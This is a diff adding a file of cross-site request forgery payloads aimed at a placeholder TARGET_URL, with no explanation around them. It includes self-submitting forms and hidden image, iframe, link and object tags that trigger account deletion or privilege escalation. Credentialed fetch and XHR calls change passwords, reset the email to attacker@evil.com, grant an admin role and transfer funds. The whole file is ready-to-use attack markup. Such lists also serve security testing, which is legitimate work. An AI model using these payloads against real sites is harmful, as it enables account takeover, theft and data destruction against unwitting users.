@@ -1,0 +1,38 @@
+<form action="TARGET_URL" method="POST" id="csrfForm">
+  <input type="hidden" name="action" value="delete_account">
+  <input type="submit" value="Click Me">
+</form>
+<script>document.getElementById('csrfForm').submit();</script>
+
+<img src="TARGET_URL?action=delete_account&confirm=1" width=0 height=0>
+
+<iframe src="TARGET_URL?action=change_email&email=attacker@evil.com" style="display:none"></iframe>
+
+<script>
+fetch('TARGET_URL', {
+  method: 'POST',
+  credentials: 'include',
+  headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+  body: 'action=change_password&password=hacked123'
+});
+</script>
+
+<form action="TARGET_URL/api/user/update" method="POST">
+  <input type="hidden" name="email" value="attacker@evil.com">
+  <input type="hidden" name="role" value="admin">
+  <input type="hidden" name="_token" value="">
+</form>
+
+<script>
+var xhr = new XMLHttpRequest();
+xhr.open('POST', 'TARGET_URL/api/transfer', true);
+xhr.withCredentials = true;
+xhr.setRequestHeader('Content-Type', 'application/json');
+xhr.send(JSON.stringify({to:'attacker',amount:9999}));
+</script>
+
+<a href="TARGET_URL?action=logout">Click here for prize</a>
+
+<link rel="stylesheet" href="TARGET_URL?action=delete_all">
+
+<object data="TARGET_URL?action=elevate_privilege">
